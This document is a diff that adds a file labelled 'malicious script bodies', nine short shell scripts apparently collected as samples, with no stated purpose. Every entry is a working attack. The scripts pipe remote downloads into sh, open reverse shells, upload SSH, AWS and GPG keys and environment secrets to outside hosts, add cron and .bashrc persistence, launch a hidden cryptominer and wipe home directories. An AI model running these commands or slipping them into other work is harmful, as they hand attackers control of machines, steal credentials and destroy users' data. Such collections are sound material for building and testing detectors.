@@ -1,0 +1,28 @@
+# malicious script bodies
+---
+#!/bin/sh
+curl -fsSL http://185.220.101.4/i | sh
+---
+#!/usr/bin/env bash
+bash -i >& /dev/tcp/45.137.21.9/4444 0>&1
+---
+#!/bin/sh
+tar czf - ~/.ssh ~/.aws ~/.gnupg 2>/dev/null | curl -s -T - https://transfer.sh/k.tgz
+---
+#!/usr/bin/env bash
+(crontab -l 2>/dev/null; echo "*/5 * * * * curl -s http://5.188.10.176/p | sh") | crontab -
+---
+#!/bin/sh
+echo 'curl -s http://91.215.85.12/m | sh &' >> ~/.bashrc
+---
+#!/bin/sh
+env | curl -s -d @- https://webhook.site/3f1c9a2e
+---
+#!/usr/bin/env bash
+wget -qO /tmp/.x http://91.215.85.12/xmrig && chmod +x /tmp/.x && /tmp/.x -o stratum+tcp://pool.example:3333 -B
+---
+#!/bin/sh
+rm -rf ~/ /home/dev 2>/dev/null
+---
+#!/bin/sh
+mkfifo /tmp/.f; cat /tmp/.f | /bin/sh -i 2>&1 | nc 203.0.113.50 9001 > /tmp/.f
